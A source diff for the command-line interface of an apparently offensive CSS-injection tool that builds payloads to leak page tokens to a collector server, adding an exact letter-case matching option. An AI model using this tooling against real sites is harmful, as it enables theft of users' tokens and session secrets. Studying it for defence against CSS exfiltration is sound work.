@@ -57,8 +57,11 @@ Commands:
     --start TEXT     Known text just before the token (omit if it starts the value)
     --end TEXT       Known text just after the token (omit if it ends the value)
     --charset NAME   hex (default), alnum, base64 or base64url
-    --window N       4 (hex default: accurate, ~4 MB) or 3 (hex: ~300 KB, more
+    --window N       4 (hex default: accurate, ~1.4 MB) or 3 (hex: ~0.3 MB, more
                      candidates; the only size for other charsets)
+    --exact          Charsets other than hex: match letter case exactly. ~4 MB
+                     instead of ~1.6 MB, but far fewer candidates for tokens over
+                     ~30 characters
     --host NAME      Inputs only: has (default) or sibling (smaller, but needs a
                      rendered next sibling)
 
@@ -75,6 +78,7 @@ Commands:
     --url-kinds LIST     a (links, default), form (form actions)
     --url-charset NAME   Charset of URL parameter values (default hex)
     --url-window N       4 (hex default) or 3
+    --url-exact          As --exact, for URL parameter values
 
   blind recon      Reset blind mode and write the discovery payload
     --out FILE
@@ -90,6 +94,7 @@ Commands:
                          defaults to the detected one. URL parameters (kinds a
                          and form) can't be detected and default to hex.
     --window N           Window size for hex fields: 4 (default) or 3
+    --exact              As for payload, for the fields that aren't hex
 
   blind tokens     Show the extracted tokens
     --wait SECONDS
@@ -105,8 +110,8 @@ Options for every command except serve and blind names:
 Options for every command that writes a payload:
   --collector URL  The collector's address from the browser rendering the
                    payload, if different (e.g. a public host or tunnel)
-  --drop-scheme    Leave "http:" or "https:" out of every URL, for a 6-10% smaller
-                   payload. Only works if the target page uses the same scheme as
+  --drop-scheme    Leave "http:" or "https:" out of every URL, for a slightly smaller
+                   payload (1-5%, up to 9% for 3-char hex). Only works if the target page uses the same scheme as
                    the collector, so never on a file:// page.
 
 LIST is comma-separated. Values starting with "-" need "=": --end=-suffix
@@ -181,6 +186,12 @@ function windowFor(opts, name, charset) {
   const size = Number(opts[name]);
   if (!windows.includes(size)) throw usage(`--${name} must be ${windows.join(' or ')} for ${charset}`);
   return size;
+}
+
+// Hex is always matched exactly.
+function exactFor(opts, name, charset) {
+  if (opts[name] && charset === 'hex') throw usage(`--${name} is for charsets other than hex`);
+  return Boolean(opts[name]);
 }
 
 function httpURL(value, name) {
@@ -263,8 +274,8 @@ const withAmbiguity = r => (r.status === 'ok' ? { ...r, ambiguous: Boolean(r.can
 
 // The parts of the server's config worth reporting. Its sample token is left
 // out, as it could be mistaken for an extracted one.
-const describeConfig = ({ selector, attribute, tokenLength, charset, windowSize, tag, hostMode }) =>
-  ({ selector, attribute, length: tokenLength, charset, window: windowSize, ...(tag === 'input' && { host: hostMode }) });
+const describeConfig = ({ selector, attribute, tokenLength, charset, windowSize, exact, tag, hostMode }) =>
+  ({ selector, attribute, length: tokenLength, charset, window: windowSize, exact, ...(tag === 'input' && { host: hostMode }) });
 
 // --- commands --------------------------------------------------------------------
 
@@ -299,6 +310,7 @@ async function payload(opts) {
     tokenLength: integer(opts, 'length', 2, 1024),
     windowSize: windowFor(opts, 'window', charset),
     charset,
+    exact: exactFor(opts, 'exact', charset),
     hostMode: oneOf(opts, 'host', ['has', 'sibling'], 'has'),
   });
   return writePayload(output, P.generateCSS(config, output.collector), describeConfig(config));
@@ -333,6 +345,7 @@ async function oneShot(opts) {
     urlKinds: listOf(opts, 'url-kinds', ['a', 'form'], ['a']),
     urlCharset,
     urlWindow: windowFor(opts, 'url-window', urlCharset),
+    urlExact: exactFor(opts, 'url-exact', urlCharset),
   };
   const { fields } = await api(output.server, '/api/blind/one-shot', cfg);
   return writePayload(output, B.generateOneShotCSS(fields, cfg, output.collector), {
@@ -383,7 +396,7 @@ async function extract(opts) {
     : [...new Set(opts.field)];
   if (!specs.length) throw new CliError('recon found no fields that can be extracted', EXIT.failed);
   const picked = specs.map(spec => pickField(spec, found.fields));
-  const configured = await api(output.server, '/api/blind', { fields: picked.map(f => ({ ...f, windowSize })) });
+  const configured = await api(output.server, '/api/blind', { fields: picked.map(f => ({ ...f, windowSize, exact: Boolean(opts.exact) })) });
   return writePayload(output, B.generateBlindCSS(configured.fields, output.collector), {
     fields: configured.fields.map(({ windowSize: window, ...f }) => ({ ...f, window })),
   });
@@ -424,16 +437,16 @@ const COMMANDS = {
   serve: [serve, { port: string, bind: string, verbose: flag }],
   payload: [payload, {
     ...WRITER, selector: string, length: string, attr: string, start: string, end: string,
-    charset: string, window: string, host: string,
+    charset: string, window: string, exact: flag, host: string,
   }],
   token: [token, WAITER],
   'blind one-shot': [oneShot, {
     ...WRITER, targets: string, 'input-names': string, 'meta-names': string, 'url-names': string,
-    'data-names': string, 'url-kinds': string, 'url-charset': string, 'url-window': string,
+    'data-names': string, 'url-kinds': string, 'url-charset': string, 'url-window': string, 'url-exact': flag,
   }],
   'blind recon': [recon, { ...WRITER, targets: string }],
   'blind fields': [fields, WAITER],
-  'blind extract': [extract, { ...WRITER, all: flag, field: { type: 'string', multiple: true }, window: string }],
+  'blind extract': [extract, { ...WRITER, all: flag, field: { type: 'string', multiple: true }, window: string, exact: flag }],
   'blind tokens': [tokens, WAITER],
   'blind names': [names, {}],
   status: [status, CLIENT],
